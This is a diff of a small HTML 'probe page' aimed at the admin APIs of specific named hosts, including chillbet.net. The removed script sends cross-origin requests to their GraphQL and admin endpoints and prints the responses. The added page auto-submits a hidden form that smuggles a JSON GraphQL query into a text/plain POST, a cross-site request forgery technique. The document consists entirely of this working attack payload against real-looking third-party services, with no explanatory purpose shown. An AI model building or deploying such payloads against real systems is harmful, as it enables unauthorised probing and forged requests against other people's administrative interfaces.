@@ -1,13 +1,4 @@
-<!doctype html><meta charset=utf-8><title>probe page</title><body><h1>probe</h1><pre id=o>start</pre><script>
-function t(label, method, url, hdrs, body){
-  try{ var x=new XMLHttpRequest(); x.open(method,url,false); if(hdrs) for(var k in hdrs) x.setRequestHeader(k,hdrs[k]); x.send(body||null);
-    return label+': S '+x.status+' BODY='+String(x.responseText||'').slice(0,200).replace(/\n/g,' ');
-  }catch(e){ return label+': ERR '+e.name; }
-}
-var out=[];
-out.push(t('dev_api_gql','GET','https://admin-api.dev.amxeox.xyz/graphql?query=%7B__typename%7D'));
-out.push(t('prod_api_gql','GET','https://admin-api.chillbet.net/graphql?query=%7B__typename%7D'));
-out.push(t('prod_admin','GET','https://admin.chillbet.net/'));
-out.push(t('prod_api_trace','GET','https://admin-api.chillbet.net/cdn-cgi/trace'));
-document.getElementById('o').textContent=out.join('\n');
-</script></body>
+<!doctype html><meta charset=utf-8><title>probe page</title><body onload="document.f.submit()"><h1>submitting</h1>
+<form name="f" method="POST" action="https://admin-api.chillbet.net/graphql" enctype="text/plain">
+<input type="hidden" name='{"query":"{__typename}","x":"' value='"}'>
+</form></body>
